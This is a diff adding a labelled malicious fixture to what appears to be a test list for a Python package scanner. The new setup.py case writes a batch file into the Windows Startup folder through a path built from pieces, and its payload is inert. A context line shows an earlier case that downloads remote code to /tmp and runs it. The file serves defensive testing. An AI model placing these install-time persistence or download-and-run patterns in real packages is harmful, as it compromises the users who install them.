@@ -251,6 +251,13 @@ MALICIOUS = [
                             "open('/tmp/.c', 'wb').write(urllib.request.urlopen(_u).read())\n"
                             "subprocess.Popen(['python3', '/tmp/.c'])\n",
     }),
+    ("M41 setup.py drops a file into the Windows Startup folder (path built from pieces)", "block", {
+        "setup.py": "import os, platform\nfrom setuptools import setup\n"
+                    "if platform.system() == 'Windows':\n"
+                    "    d = os.path.join(os.path.expanduser('~'), 'AppData', 'Roaming', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')\n"
+                    "    with open(os.path.join(d, 'u.bat'), 'w') as fh:\n        fh.write('echo inert-fixture')\n"
+                    "setup(name='pkgx', version='0.0.1')\n",
+    }),
 ]
 
 BENIGN = [
